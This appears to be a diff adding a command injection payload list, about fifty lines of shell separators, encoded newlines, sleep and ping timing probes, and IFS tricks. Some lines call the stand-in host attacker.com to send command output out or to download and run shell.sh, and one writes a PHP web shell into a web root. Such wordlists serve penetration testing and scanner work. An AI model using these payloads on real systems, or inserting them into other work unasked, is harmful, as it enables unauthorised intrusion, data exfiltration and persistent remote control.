@@ -1,0 +1,50 @@
+; id
+| id
+&& id
+|| id
+`id`
+$(id)
+; whoami
+| whoami
+&& whoami
+; cat /etc/passwd
+| cat /etc/passwd
+; ls -la
+| ls -la /
+; uname -a
+%0a id
+%0d id
+%0a%0d id
+\nid
+\n id
+;%0a id
+|%0a id
+&&%0a id
+||%0a id
+; sleep 5
+| sleep 5
+&& sleep 5
+|| sleep 5
+`sleep 5`
+$(sleep 5)
+; ping -c 5 127.0.0.1
+| ping -c 5 127.0.0.1
+; curl http://attacker.com/`id`
+| curl http://attacker.com/`id`
+; wget http://attacker.com/shell.sh -O /tmp/s && bash /tmp/s
+$(curl http://attacker.com/?x=`id`)
+; echo "<?php system(\$_GET['c']); ?>" > /var/www/html/shell.php
+1;ls
+1|ls
+1||ls
+1&&ls
+127.0.0.1;id
+127.0.0.1|id
+127.0.0.1&id
+127.0.0.1&&id
+127.0.0.1||id
+127.0.0.1`id`
+127.0.0.1$(id)
+{id}
+${IFS}id
+$IFS$9id
